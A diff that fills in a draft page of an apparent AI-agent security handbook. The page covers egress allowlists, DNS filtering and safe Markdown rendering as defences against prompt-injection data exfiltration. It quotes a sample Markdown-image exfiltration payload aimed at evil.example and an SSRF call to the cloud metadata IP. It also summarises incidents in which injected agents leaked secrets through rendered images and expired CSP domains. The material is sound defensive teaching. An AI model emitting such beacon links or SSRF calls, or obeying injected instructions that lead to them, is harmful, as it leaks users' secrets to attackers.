@@ -1,50 +1,60 @@
-<!-- asp:meta id=K18 level=201 status=planned last_reviewed=never template=technique -->
+<!-- asp:meta id=K18 level=201 status=draft last_reviewed=2026-11 template=technique -->
 # Egress allowlists, DNS filtering & URL rendering policies
 
-> **ASP-K18** · 🟡 201 · Family: network · Maturity: (🧪 research · 🔧 emerging · ✅ production) · Status: 🚧 Planned · Last reviewed: —
-
-<!-- asp:planned-outline:start (delete this block once the page is written) -->
-> [!NOTE]
-> **Planned outline.** This page is a stub. Want to write it? See [CONTRIBUTING.md](../../CONTRIBUTING.md).
->
-> - **Covers:** deny-by-default egress, rendering policies for links and images
-> - **Diagrams:** egress gate
-> - **Related:** A05, L03
-<!-- asp:planned-outline:end -->
+> **ASP-K18** · 🟡 201 · Family: network · Maturity: ✅ production · Status: ✍️ Draft · Last reviewed: 2026-11
 
 ## The intuition
 
-<!-- One paragraph a newcomer can follow. -->
+**Indirect prompt injection wins only if stolen data has somewhere to go (`T04`, `A05`).** Because LLMs encode secrets neatly into query strings (`![x](https://evil.example/leak?d=SECRET)`), webhook JSON, or `fetch_url("http://169.254.169.254/...")` SSRF calls (`L03`, `L07`), **controlling outbound traffic at the network boundary (`egress proxy`) AND inside chat UI renderers (`CSP / Markdown policy`)** cuts off exfiltration even when the model is completely compromised (`B01`, `B11`).
 
 ## The picture
 
 ```mermaid
 flowchart LR
+    classDef untrusted fill:#ffebe9,stroke:#cf222e,color:#82071e
     classDef control fill:#fff8c5,stroke:#9a6700,color:#4d2d00
-    In["Input"] --> T["Technique"]:::control --> Out["Outcome"]
+    classDef trusted fill:#dafbe1,stroke:#1a7f37,color:#116329
+
+    Out["🟥 Outbound Request / Image URL<br/>from Agent OR Markdown UI"]:::untrusted --> L1{"🟨 Layer 1: UI Render Gate (K21)<br/>• Strip / proxy external img & unfurl<br/>• Strict active CSP allowlist"}:::control
+    L1 --> L2{"🟨 Layer 2: Network Egress Proxy (L07)<br/>• Resolve DNS -> reject private / IMDS IP<br/>• Deny-by-default host allowlist<br/>• Disable HTTP redirects · block DNS leaks"}:::control
+    L2 -->|"Approved global host"| OK["🟩 Allowed Vendor / Docs Host"]:::trusted
+    L2 -->|"169.254.169.254 / evil.example / DNS tunnel"| Drop["🛑 Blocked Egress"]:::untrusted
+    linkStyle 2 stroke:#1a7f37,stroke-width:2px
+    linkStyle 3 stroke:#cf222e,stroke-width:2px
 ```
+
+Notice why **UI rendering (`K21`) and network egress proxies must work together**: `EchoLeak` (`B01`) and `ForcedLeak` (`B11`) leaked secrets **via the user's browser**, bypassing server firewalls completely when expired CSP hosts or proxy image URLs stayed allowlisted.
 
 ## How it works
 
-<!-- Mechanism. Pseudo-code where it helps. -->
+1. **Deny-by-default outbound firewalling (`L17` / agent containers):** Strip direct internet & raw UDP/DNS (`port 53`) access inside agent execution containers (`preventing DNS-tunnel exfil via evil.com lookups`). Route all allowed HTTP/HTTPS traffic through a **central authenticating egress proxy** (`S01`, `S03`).
+2. **Enforce scheme, host allowlist, AND resolved-IP checks (`Lab L07`):** Before every `fetch_url` / webhook connect (`F14`, `K15`):
+   - Allow only `http`/`https` (block `file://`, `gopher://`) and forbid `user@host` authority confusion.
+   - Match exact normalized hostname (`trailing-dot normalization`, avoiding `Perplexity Comet B09` bypasses) against an explicit `ALLOWED_HOSTS` set.
+   - Resolve DNS once right before connect and verify every IP passes Python `ipaddress.is_global` (`rejecting loopback 127.0.0.0/8 / ::1, link-local 169.254.0.0/16 IMDS, RFC1918 private 10/172.16/192.168, and DNS rebinding`) — **and disable automatic HTTP `3xx` redirects**!
+3. **Lock down CSP & Markdown rendering (`B01`, `B11`, `Lab L03`):** Disable remote image auto-loading, link unfurling, and dynamic external URLs from LLM outputs (`K21`); audit CSP/Trusted URL hostnames continuously so `$5` expired domains cannot revive exfiltration channels (`ForcedLeak`, `B11`).
 
 ## What it stops — and what it doesn't
 
 | Stops | Does not stop |
 |---|---|
-|  |  |
+| Arbitrary webhook/HTTP exfiltration (`A05`), Markdown image beacons (`L03`), cloud IMDS & internal SSRF (`L07`), and browser DNS-tunnel leaks | Exfiltration abusing an **intentionally allowlisted external SaaS** already permitted for work (`e.g. posting secrets inside a public GitHub PR comment on github.com`, `B02`) |
+| Expired-domain CSP bypasses (`ForcedLeak`) once stale domains are scrubbed cleanly | Exfiltration through **local authorized output channels** unless paired with Rule-of-Two taint locks (`D04`, `K13`) |
 
 ## Costs & trade-offs
 
-<!-- Latency, utility loss, false positives, engineering effort. -->
+- **Allowlist maintenance:** Legitimate web-browsing or SaaS integrations must register explicit approved domains; broad `*` wildcard allowlists (`"allow *.amazonaws.com"`) collapse protection because attackers also host buckets/proxies on major clouds (`B11`, `Azure Blob` bypasses).
+- **Redirect & proxy latency:** Disabling HTTP redirects and resolving pinned IPs through a central proxy adds mild routing plumbing cleanly handled once in shared client libraries.
 
 ## Where it comes from
 
-<!-- Paper(s) and reference implementations. Several, not one. Verified citations only. -->
+- **Classic origin:** Egress filtering (`FW` allowlists), SSRF defense (`F14`), Content Security Policy (`F15`).
+- **Agentic incidents:** ChatGPT plugins / Bard / Slack AI (`A05`), `EchoLeak` (`B01`, `CVE-2025-32711`), `ForcedLeak` (`B11`), `AgentFlayer`, `Perplexity Comet` (`B09`), and `mcp-atlassian` unauth SSRF (`CVE-2026-27826`).
 
 ## Related techniques
 
-<!-- Links to other K pages and D pattern pages. -->
+- [A05 · Data exfiltration channels](../../04-attack-classes/A05-exfiltration-channels/README.md) · [K21 · Safe rendering](K21-safe-rendering.md) · [K15 · Argument guards](K15-argument-guards.md)
+- **Break-and-Fix labs:** [L03 · Markdown image exfil](../../labs/L03-markdown-image-exfil/README.md) · [L07 · SSRF in a fetch tool](../../labs/L07-ssrf/README.md)
 
 ---
 [⬅ Back to Part 7B](README.md) · [🏠 Home](../../README.md)
